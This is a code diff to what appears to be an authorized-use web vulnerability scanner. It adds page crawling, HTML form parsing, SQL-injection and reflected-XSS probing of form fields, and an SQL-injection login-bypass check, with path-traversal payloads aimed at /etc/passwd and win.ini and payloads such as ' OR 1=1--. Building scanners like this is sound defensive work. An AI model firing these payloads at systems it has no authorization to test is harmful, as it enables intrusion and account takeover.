@@ -16,6 +16,7 @@ import json
 import random
 import re
 import string
+from html import unescape
 from typing import Any
 from urllib.parse import parse_qsl, quote, urlencode, urljoin, urlparse, urlunparse
 
@@ -49,6 +50,74 @@ ID_PATH = re.compile(r"^/(?:rest|api)/[A-Za-z-]+/$")  # e.g. /rest/basket/ -> /r
 TRAVERSAL_PAYLOADS = ["../../../../../../etc/passwd", "..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
                       "....//....//....//....//etc/passwd", "..\\..\\..\\..\\..\\windows\\win.ini"]
 LOGIN_PAYLOADS = ["' OR 1=1--", "' OR '1'='1'--", "admin'--"]
+
+
+HREF_RE = re.compile(r"""<a\b[^>]*?\bhref\s*=\s*["']([^"'#][^"']*)["']""", re.IGNORECASE)
+FORM_RE = re.compile(r"<form\b([^>]*)>(.*?)</form>", re.IGNORECASE | re.DOTALL)
+FIELD_RE = re.compile(r"<(input|textarea|select)\b([^>]*)>", re.IGNORECASE)
+ATTR_RE = re.compile(r"""([\w-]+)\s*=\s*(?:"([^"]*)"|'([^']*)'|([^\s>]+))""")
+STATIC_EXT = re.compile(r"\.(?:css|js|png|jpe?g|gif|svg|ico|woff2?|ttf|eot|pdf|zip|gz|mp4|mp3|webp|xml|txt)$",
+                        re.IGNORECASE)
+USER_FIELD = re.compile(r"user|uid|login|email|mail|name|account", re.IGNORECASE)
+
+
+def _attrs(s: str) -> dict[str, str]:
+    return {m.group(1).lower(): unescape(m.group(2) or m.group(3) or m.group(4) or "") for m in ATTR_RE.finditer(s)}
+
+
+def parse_forms(html: str, page_url: str) -> list[dict[str, Any]]:
+    """Forms on a page: absolute action URL, method, field -> default value, field -> input type."""
+    out = []
+    for fattrs, body in FORM_RE.findall(html[:1_000_000]):
+        a = _attrs(fattrs)
+        fields: dict[str, str] = {}
+        types: dict[str, str] = {}
+        for tag, attrs in FIELD_RE.findall(body):
+            fa = _attrs(attrs)
+            name = fa.get("name")
+            if not name:
+                continue
+            types[name] = (fa.get("type") or ("text" if tag.lower() == "input" else tag.lower())).lower()
+            if types[name] in ("submit", "button", "image", "reset", "file"):
+                if types[name] == "submit":
+                    fields[name] = fa.get("value", "")
+                else:
+                    types.pop(name)
+                continue
+            fields[name] = fa.get("value", "")
+        if fields:
+            out.append({"url": urljoin(page_url, a.get("action") or page_url),
+                        "method": "post" if a.get("method", "get").lower() == "post" else "get",
+                        "fields": fields, "types": types})
+    return out
+
+
+def _dedupe_params(urls: list[str]) -> list[str]:
+    """One URL per (path, parameter names): index.jsp?content=a.htm and ?content=b.htm test the same input."""
+    seen: dict[tuple[str, tuple[str, ...]], str] = {}
+    for u in urls:
+        p = urlparse(u)
+        seen.setdefault((p.netloc + p.path, tuple(sorted(k for k, _ in parse_qsl(p.query, True)))), u)
+    return list(seen.values())
+
+
+def _cookie_names(r: HttpResult) -> set[str]:
+    return {c.split("=", 1)[0].strip() for c in r.cookies}
+
+
+def _login_succeeded(bogus: HttpResult, r: HttpResult) -> bool:
+    """Compare a bogus login with a payload login: a different post-login redirect, new session cookies,
+    or the login form disappearing means the payload logged in."""
+    loc_b, loc_r = bogus.headers.get("location", ""), r.headers.get("location", "")
+    if 300 <= r.status < 400 and loc_r and urlparse(loc_r).path != urlparse(loc_b).path \
+            and not re.search(r"login|signin|error|fail", loc_r, re.IGNORECASE):
+        return True
+    new_cookies = _cookie_names(r) - _cookie_names(bogus)
+    if new_cookies and r.status < 400 and not (300 <= r.status < 400 and re.search(r"login|error", loc_r, re.IGNORECASE)):
+        return True
+    pw_field = re.compile(r"type\s*=\s*[\"']?password", re.IGNORECASE)
+    return r.status == 200 and bogus.status == 200 and bool(pw_field.search(bogus.body)) \
+        and not pw_field.search(r.body)
 
 
 def _rand(n: int = 8) -> str:
@@ -85,20 +154,35 @@ class ActivePhase(Phase):
         cfg = ctx.cfg.section("active")
         if not cfg.get("enabled"):
             self.log.info("Active testing disabled (use --active on authorized targets)")
-            return {"skipped": True, "reason": "not enabled (--active)", "tests": []}
+            return {"skipped": True, "tests": [],
+                    "reason": "not enabled - add --active (CLI), use 'scan --active' / 'set active on' "
+                              "in the shell, or run blast"}
         self.ctx = ctx
         self.max_endpoints = int(cfg.get("max_endpoints", 150))
         self.tests: list[dict[str, Any]] = []
         self.reported: set[tuple[str, str]] = set()
         self.token: str | None = None
 
-        for base in ctx.live_base_urls():
-            eps = self._endpoints(base)
-            param_urls = [u for u in eps if urlparse(u).query]
+        self.max_pages = int(cfg.get("crawl_pages", 40))
+        self.forms: list[dict[str, Any]] = []
+        crawled: dict[str, Any] = {}
+        bases = ctx.live_base_urls()
+        if not bases:
+            self.log.warning("Active testing: no live HTTP targets from the probe phase, nothing to test")
+
+        for base in bases:
+            # Server-rendered sites (JSP/PHP/ASP) expose their inputs as links and forms, not in JS:
+            # crawl same-origin HTML pages so those parameters get tested too.
+            links, forms = await self._crawl(base)
+            crawled[base] = {"pages_links": len(links), "forms": len(forms)}
+            self.forms += forms
+            eps = list(dict.fromkeys(self._endpoints(base) + links))
+            param_urls = _dedupe_params([u for u in eps if urlparse(u).query])
             api_paths = [u for u in eps if not urlparse(u).query and re.search(r"/(api|rest)/", u)]
-            await ctx.run_tasks(f"param fuzzing {base}", [(u, k) for u in param_urls
+            await ctx.run_tasks(f"param fuzzing {base}", [(u, k) for u in param_urls[: self.max_endpoints]
                                                           for k, _ in parse_qsl(urlparse(u).query, True)],
                                 self._fuzz_param)
+            await ctx.run_tasks(f"form testing {base}", forms[: self.max_endpoints], self._fuzz_form)
             await ctx.run_tasks(f"path injection {base}", api_paths[: self.max_endpoints], self._path_sqli)
             for u in eps:
                 if LOGIN_PATH.search(urlparse(u).path):
@@ -107,8 +191,129 @@ class ActivePhase(Phase):
             await self._api_access(base, eps)
             await self._null_byte(base)
 
-        return {"tests": self.tests, "token_obtained": bool(self.token),
-                "stats": {"tests": len(self.tests), "vulnerable": sum(t["vulnerable"] for t in self.tests)}}
+        if bases and not self.tests:
+            self.log.warning("Active testing found no inputs to test (no parameters, forms, API or login "
+                             "endpoints were discovered on %s)", ", ".join(bases))
+        return {"tests": self.tests, "token_obtained": bool(self.token), "crawl": crawled,
+                "forms": [{k: f[k] for k in ("url", "method", "fields")} for f in self.forms],
+                "stats": {"tests": len(self.tests), "vulnerable": sum(t["vulnerable"] for t in self.tests),
+                          "forms": len(self.forms)}}
+
+    # ----------------------------------------------------------------------------- crawler
+    async def _crawl(self, base: str) -> tuple[list[str], list[dict[str, Any]]]:
+        """Breadth-first crawl of same-origin HTML pages: links that carry query parameters and forms."""
+        origin = urlparse(base).netloc
+        queue, seen = [base + "/"], {base + "/"}
+        links: dict[str, None] = {}
+        forms: dict[tuple[str, str, tuple[str, ...]], dict[str, Any]] = {}
+        pages = 0
+        while queue and pages < self.max_pages:
+            page = queue.pop(0)
+            r = await self.ctx.http.get(page, max_body=1_000_000)
+            pages += 1
+            if not r or r.status != 200 or "html" not in r.headers.get("content-type", "html"):
+                continue
+            here = r.final_url
+            for href in HREF_RE.findall(r.body):
+                u = urljoin(here, unescape(href.strip())).split("#")[0]
+                pu = urlparse(u)
+                if pu.scheme not in ("http", "https") or pu.netloc != origin or STATIC_EXT.search(pu.path):
+                    continue
+                if pu.query:
+                    links[u] = None
+                key = u if pu.query else pu._replace(query="").geturl()
+                if key not in seen and len(seen) < self.max_pages * 10:
+                    seen.add(key)
+                    queue.append(u)
+            for f in parse_forms(r.body, here):
+                if urlparse(f["url"]).netloc == origin:
+                    forms.setdefault((f["method"], urlparse(f["url"]).path, tuple(sorted(f["fields"]))), f)
+        return list(links), list(forms.values())
+
+    # ----------------------------------------------------------------------------- forms
+    async def _send_form(self, f: dict[str, Any], values: dict[str, str]) -> HttpResult | None:
+        if f["method"] == "post":
+            return await self.ctx.http.request("POST", f["url"], data=values, allow_redirects=False,
+                                               max_body=300_000)
+        return await self.ctx.http.get(f["url"].split("?")[0] + "?" + urlencode(values), allow_redirects=False,
+                                       max_body=300_000)
+
+    async def _fuzz_form(self, f: dict[str, Any]) -> None:
+        base_vals = {k: (v or "test") for k, v in f["fields"].items()}
+        fillable = [k for k in f["fields"] if f["types"].get(k) not in ("hidden", "submit", "password",
+                                                                         "checkbox", "radio")]
+        where = f"{f['method'].upper()} {f['url']}"
+        if f["method"] == "get":
+            for k in fillable:  # GET forms are just parameters
+                await self._fuzz_param((f["url"].split("?")[0] + "?" + urlencode(base_vals), k))
+            return
+        base_r = await self._send_form(f, base_vals)
+        base_err = bool(base_r and SQL_ERRORS.search(base_r.body))
+        for k in fillable:
+            for p in ("'", "\"", "')"):
+                r = await self._send_form(f, {**base_vals, k: base_vals[k] + p})
+                self._verbose_error(r, f["url"])
+                m = SQL_ERRORS.search(r.body) if r else None
+                if m and not base_err:
+                    self._record("sqli-form", f"{where} [{k}]", True, m.group(0))
+                    self._report("sqli", f["url"], title=f"SQL injection in form field '{k}'", severity="high",
+                                 description=f"Submitting {p!r} in '{k}' triggers a database error, so the input "
+                                             "is concatenated into SQL.",
+                                 evidence=f"{where} {k}={base_vals[k] + p} -> HTTP {r.status}: "
+                                          f"{truncate(r.body[max(0, m.start() - 60):m.end() + 100], 300)}",
+                                 remediation="Use parameterized queries for every query.", tags=["active", "sqli"])
+                    break
+            else:
+                self._record("sqli-form", f"{where} [{k}]", False)
+            canary = f"rp{_rand(4)}"
+            r = await self._send_form(f, {**base_vals, k: f"{canary}\"'><zq{canary}>"})
+            hit = bool(r and f"<zq{canary}>" in r.body and "html" in r.headers.get("content-type", ""))
+            self._record("xss-form", f"{where} [{k}]", hit)
+            if hit:
+                self._report("xss", f["url"], title=f"Reflected XSS in form field '{k}'", severity="medium",
+                             description="The submitted value is reflected into HTML without encoding.",
+                             evidence=f"{where} {k}=<zq{canary}> reflected unencoded",
+                             remediation="Context-aware output encoding; strict Content-Security-Policy.",
+                             tags=["active", "xss"])
+        if any(t == "password" for t in f["types"].values()):
+            await self._form_login_bypass(f, fillable)
+
+    async def _form_login_bypass(self, f: dict[str, Any], fillable: list[str]) -> None:
+        """HTML login form: does a SQLi username log in without the password?"""
+        user = next((k for k in fillable if USER_FIELD.search(k)), fillable[0] if fillable else None)
+        pw = next(k for k, t in f["types"].items() if t == "password")
+        if not user:
+            return
+        vals = {k: (v or "test") for k, v in f["fields"].items()}
+        bogus = await self._send_form(f, {**vals, user: f"rp{_rand(8)}", pw: _rand(12)})
+        if not bogus:
+            return
+        for p in LOGIN_PAYLOADS:
+            r = await self._send_form(f, {**vals, user: p, pw: _rand(12)})
+            self._verbose_error(r, f["url"])
+            if not r:
+                continue
+            if _login_succeeded(bogus, r):
+                self._record("sqli-login-form", f"POST {f['url']}", True, p)
+                self._report("auth-bypass", f["url"], title="SQL injection authentication bypass",
+                             severity="critical",
+                             description=f"Logging in with {p!r} as '{user}' and a random password succeeds.",
+                             evidence=f"POST {f['url']} {user}={p!r} -> HTTP {r.status} "
+                                      f"{r.headers.get('location', '')} (bogus login -> HTTP {bogus.status} "
+                                      f"{bogus.headers.get('location', '')}); new cookies: "
+                                      f"{', '.join(sorted(_cookie_names(r) - _cookie_names(bogus))) or '-'}",
+                             remediation="Use parameterized queries in the login query; add MFA.",
+                             tags=["active", "auth-bypass", "sqli"])
+                return
+            m = SQL_ERRORS.search(r.body)
+            if m:
+                self._record("sqli-login-form", f"POST {f['url']}", True, m.group(0))
+                self._report("sqli", f["url"], title=f"SQL injection in login field '{user}'", severity="high",
+                             description="Login input reaches a SQL query unescaped (database error returned).",
+                             evidence=f"POST {f['url']} -> {truncate(m.group(0), 120)}",
+                             remediation="Use parameterized queries.", tags=["active", "sqli"])
+                return
+        self._record("sqli-login-form", f"POST {f['url']}", False)
 
     # ----------------------------------------------------------------------------- inputs
     def _endpoints(self, base: str) -> list[str]:
